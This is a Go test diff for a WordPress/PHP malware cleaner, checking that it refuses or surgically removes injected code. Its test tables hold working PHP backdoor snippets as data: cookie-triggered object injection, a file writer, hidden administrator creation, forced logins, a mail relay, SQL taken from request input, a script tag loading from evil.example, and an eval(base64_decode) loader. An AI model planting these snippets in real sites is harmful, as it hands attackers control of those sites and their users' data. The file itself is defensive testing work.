@@ -212,3 +212,114 @@ func TestAutoCleanIgnoresCharacterChainInComment(t *testing.T) {
 		t.Fatalf("want only the injected line gone, file is now:\n%s", got)
 	}
 }
+
+// siteBlock returns a file whose first PHP block runs code and whose second
+// block holds a line the cleaner can remove.
+func siteBlock(code string) string {
+	return "<?php " + code + " ?>\n<?php echo 'site';\n" + remoteLoaderLine + "\n"
+}
+
+// A backdoor in the first block must not stay behind a "cleaned" report when
+// the cleaner cannot prove that the block is an injection.
+func TestAutoCleanRefusesBackdoorInKeptFirstBlock(t *testing.T) {
+	for name, code := range map[string]string{
+		"object injection": "if (isset($_COOKIE['zq'])) { $o = unserialize(base64_decode($_COOKIE['zq'])); }",
+		"file writer":      "if (isset($_POST['f'])) { (new SplFileObject($_POST['f'], 'w'))->fwrite(base64_decode($_POST['d'])); }",
+		"administrator":    "if (isset($_COOKIE['zq'])) { $u = wp_create_user('support', base64_decode($_COOKIE['zq'])); $u = new WP_User($u); $u->set_role('administrator'); }",
+		"mail relay":       "if (isset($_POST['to'])) { mail($_POST['to'], $_POST['s'], base64_decode($_POST['m'])); }",
+		"open redirect":    "if (isset($_COOKIE['zq'])) { header('Location: ' . base64_decode($_COOKIE['zq'])); exit; }",
+	} {
+		t.Run(name, func(t *testing.T) {
+			content := siteBlock(code)
+			if got := autoCleanSample(t, content); got != content {
+				t.Fatalf("file changed although the backdoor stays:\n%s", got)
+			}
+		})
+	}
+}
+
+func TestSurgicalCleanRefusesUnclearFirstBlock(t *testing.T) {
+	const pad = " // base64_decode qwertyuiopasdfghjklzxcvbnm QWERTYUIOP 0123456789"
+	for name, code := range map[string]string{
+		"file read":             "echo file_get_contents(base64_decode($_GET['f']));",
+		"query":                 "mysqli_query($db, base64_decode($_POST['q']));",
+		"stored redirect":       "header('Location: ' . base64_decode(get_option('zq')));",
+		"stored query":          "$wpdb->query(base64_decode(get_option('zq')));",
+		"plain cookie login":    "if ($_COOKIE['k'] === 'x') { wp_set_auth_cookie(1); }" + pad,
+		"login without request": "add_action('init', 'zq'); function zq() { wp_set_current_user(1); }" + pad,
+		"role on init":          "$u = new WP_User(7); $u->set_role('administrator');" + pad,
+		"files":                 "$z = $_FILES['f']['tmp_name'];" + pad,
+		"raw body":              "$wpdb->query(file_get_contents('ph' . 'p://input'));" + pad,
+		"filter":                "$wpdb->query(filter_input(INPUT_GET, 'q'));" + pad,
+		"variable name":         "$n = '_CO' . 'OKIE'; $wpdb->query($$n['q']);" + pad,
+		"escaped text":          "echo \"\\x3c\\x73cript src=//evil.example>\";" + pad,
+		"printed":               "echo base64_decode(get_option('zq'));" + pad,
+		"short echo":            "?><?= $a = base64_decode(get_option('zq')) ?>\n<?php $b = 1;" + pad,
+		"printed variable":      "$a = base64_decode(get_option('zq')); echo $a;" + pad,
+		"interpolated":          "$a = base64_decode(get_option('zq')); echo \"<p>$a</p>\";" + pad,
+		"braced name":           "$a = base64_decode(get_option('zq')); echo \"<p>${a}</p>\";" + pad,
+		"copied":                "$a = base64_decode(get_option('zq')); $b = trim($a); $c = $b . 'x'; echo $c;" + pad,
+		"alias":                 "$b = &$a; $a = base64_decode(get_option('zq')); echo $b;" + pad,
+		"array element":         "$a['k'] = base64_decode(get_option('zq')); foreach ($a as $v) echo $v;" + pad,
+		"object":                "$a = new stdClass; $a->k = base64_decode(get_option('zq')); foreach ($a as $v) echo $v;" + pad,
+		"property":              "class A { private $k; function a() { $this->k = base64_decode(get_option('zq')); } function b($c) { return $c . $this->k; } }" + pad,
+		"printed object":        "class A { private $k; function a() { $this->k = base64_decode(get_option('zq')); } function b() { foreach ($this as $v) echo $v; } }" + pad,
+		"public property":       "class A { public $k; function a() { $this->k = base64_decode(get_option('zq')); } } $a = new A; foreach ($a as $v) echo $v;" + pad,
+		"static property":       "class A { static $k; function a() { self::$k = base64_decode(get_option('zq')); echo A::$k; } }" + pad,
+		"filter result":         "add_filter('the_content', 'zq'); function zq($c) { return $c . base64_decode(get_option('zq')); }" + pad,
+		"decoder as filter":     "add_filter('option_zq', 'base64_decode');" + pad,
+		"by reference":          "function zq(&$a) { $a = base64_decode(get_option('zq')); } zq($b); echo $b;" + pad,
+		"global":                "function zq() { global $a; $a = base64_decode(get_option('zq')); } zq(); echo $a;" + pad,
+		"read as global":        "$a = base64_decode(get_option('zq')); function zq() { global $b, $a; echo $a; }" + pad,
+		"captured":              "$a = base64_decode(get_option('zq')); add_action('wp_footer', function () use ($a) { echo $a; });" + pad,
+		"captured by reference": "$z = function () use (&$a) { $a = base64_decode(get_option('zq')); }; echo $a;" + pad,
+		"compact":               "$a = base64_decode(get_option('zq')); $b = compact('a'); echo $b['a'];" + pad,
+		"named argument":        "echo str_replace(replace: '', subject: 'x', search: 'y') . strtr(string: 'a', to: base64_decode(get_option('zq')), from: 'a');" + pad,
+		"assigned in a call":    "echo strlen($a = base64_decode(get_option('zq'))), $a;" + pad,
+		"own function":          "namespace X; function strlen($s) { echo $s; } strlen(base64_decode(get_option('zq')));" + pad,
+		"list":                  "list($a) = array(base64_decode(get_option('zq'))); echo $a;" + pad,
+		"call in a string":      "$a = base64_decode(get_option('zq')); echo strlen(\"{$b->show($a)}\");" + pad,
+		"returned assignment":   "function zq() { return $a = base64_decode(get_option('zq')); }" + pad,
+		"capability row":        "update_user_meta(7, 'wp_capabilities', array('administrator' => true));" + pad,
+		"other decoder":         "$a = openssl_decrypt(get_option('zq'), 'aes-256-ctr', 'k'); echo $a;" + pad,
+	} {
+		t.Run(name, func(t *testing.T) {
+			got, _, err := surgicalClean([]byte(siteBlock(code)))
+			if err == nil || !strings.Contains(err.Error(), "manual review required") {
+				t.Fatalf("error %v, cleaned content:\n%s", err, got)
+			}
+		})
+	}
+	// The decoder in a comment keeps the block unclear, so the block may
+	// serve the request data that a later block reads.
+	helper := "function zq($s) { global $wpdb; return $wpdb->get_results($s); }" + pad
+	content := strings.Replace(siteBlock(helper), "echo 'site';", "print_r(zq($_POST['s']));", 1)
+	if got, _, err := surgicalClean([]byte(content)); err == nil {
+		t.Fatalf("helper for a later block stays:\n%s", got)
+	}
+}
+
+func TestSurgicalCleanKeepsHarmlessDecodedValues(t *testing.T) {
+	const pad = " // qwertyuiopasdfghjklzxcvbnm QWERTYUIOP 0123456789"
+	for name, code := range map[string]string{
+		"signing key":  "class A { private $k; function a() { $this->k = trim( base64_decode( get_option( 'key' ) ) ); } function b( $d, $s ) { return hash_equals( $s, hash_hmac( 'sha256', $d, $this->k ) ); } }" + pad,
+		"length check": "$raw = base64_decode(get_option('key')); if (strlen($raw) < 32) { $ok = false; } $raw = '';" + pad,
+		"other names":  "function a() { $k = base64_decode(get_option('key')); unset($k); } function b($k) { echo $k; }" + pad,
+		"parameter":    "$k = base64_decode(get_option('key')); unset($k); function b($k) { echo $k; }" + pad,
+		"other key":    "$c['key'] = base64_decode(get_option('key')); $c['name'] = 'Shop'; echo $c['name'];" + pad,
+	} {
+		t.Run(name, func(t *testing.T) {
+			content := siteBlock(code)
+			want := strings.TrimSuffix(content, remoteLoaderLine+"\n")
+			if got, _, err := surgicalClean([]byte(content)); err != nil || got != want {
+				t.Fatalf("error %v, cleaned content:\n%s", err, got)
+			}
+		})
+	}
+	// Once the injected line is gone nothing in the block looks like malware,
+	// so the site's own request handling in later blocks is its own business.
+	content := "<?php\n$host = 'db.example';\neval(base64_decode('" + strings.Repeat("QUJDREVGRw==", 20) + "'));\n?>\n<?php echo esc_html($_GET['s']);\n"
+	if got, _, err := surgicalClean([]byte(content)); err != nil || got != "<?php\n$host = 'db.example';\n?>\n<?php echo esc_html($_GET['s']);\n" {
+		t.Fatalf("error %v, cleaned content:\n%s", err, got)
+	}
+}
